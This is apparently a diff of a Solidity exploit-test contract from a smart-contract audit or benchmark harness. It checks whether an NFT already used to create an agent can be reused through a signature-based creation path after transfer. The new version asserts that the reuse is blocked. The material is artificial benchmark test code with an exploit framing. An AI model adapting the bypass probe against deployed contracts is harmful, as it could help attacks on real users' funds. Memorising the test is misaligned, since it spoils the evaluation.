@@ -1,45 +1,61 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
+
 import "./ExhibitHarness.sol";
 import "../MockERC721.sol";
 
 contract Exploit_434_L01_r1 is ExhibitHarness {
-    function _setupNftAndLock(address alice, MockERC721 nft) private {
-        blueprint.setNFTContractAddress(address(nft));
-        nft.mint(alice, 123);
-        vm.prank(alice);
-        blueprint.createAgentWithNFT(bytes32(uint256(1)), "proposalA", address(0), "urlA", 123);
+    MockERC721 private nft;
+    address private alice;
+    address private bob;
+    uint256 private constant BOB_PK = 0xB0B;
+    string private constant PROPOSAL = "proposal";
+    string private constant URL = "https://app.crestal.network";
+
+    function _bobProbe(bytes32 projectId, uint256 tokenId) private returns (bool) {
+        bytes32 digest = blueprint.getRequestDeploymentDigest(projectId, PROPOSAL, URL);
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(BOB_PK, digest);
+        bytes memory sig = abi.encodePacked(r, s, v);
+
+        bytes memory data = abi.encodeWithSelector(
+            BlueprintCore.createAgentWithSigWithNFT.selector,
+            projectId,
+            PROPOSAL,
+            address(0),
+            URL,
+            sig,
+            tokenId
+        );
+
+        vm.startPrank(bob);
+        bool ok = _probe("nftSigAgent", address(blueprint), data);
+        vm.stopPrank();
+        return ok;
     }
 
     function exploit() internal override {
         _impact("token_decimals", 18);
 
-        MockERC721 nft = new MockERC721();
-        address alice = address(0xA11CE1);
-        uint256 pk = 0xB0B;
-        address bob = vm.addr(pk);
-        _attacker(bob);
+        alice = address(0xA11CE);
+        bob = vm.addr(BOB_PK);
 
-        _setupNftAndLock(alice, nft);
+        nft = new MockERC721();
+        blueprint.setNFTContractAddress(address(nft));
 
-        // Simulate NFT transfer to Bob (MockERC721.transferFrom is a no-op stub)
+        nft.mint(alice, 123);
+        nft.mint(bob, 124);
+
+        bool okBefore = _bobProbe(keccak256("before"), 124);
+        assertTrue(okBefore, "before probe failed");
+
+        _attacker(alice);
+        vm.prank(alice);
+        blueprint.createAgentWithNFT(keccak256("attack"), PROPOSAL, address(0), URL, 123);
+
+        // Simulate transfer of the already-used NFT 123 to Bob.
         nft.mint(bob, 123);
 
-        bytes32 pid = bytes32(uint256(2));
-        string memory prop = "proposalB";
-        string memory url = "urlB";
-        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, prop, url);
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(pk, digest);
-        bytes memory sig = abi.encodePacked(r, s, v);
-
-        vm.prank(bob);
-        (bool ok, bytes memory ret) = address(blueprint).call(
-            abi.encodeWithSelector(
-                blueprint.createAgentWithSigWithNFT.selector, pid, prop, address(0), url, sig, 123
-            )
-        );
-        // If the WithSig path skips the nftTokenIdMap check, this succeeds (bypass).
-        // If it reverts, the lock extends to both paths (no bypass).
-        assertTrue(ok, "WithSig path also blocked - lock extends to both paths");
+        bool okAfter = _bobProbe(keccak256("after"), 123);
+        assertFalse(okAfter, "after probe succeeded");
     }
 }
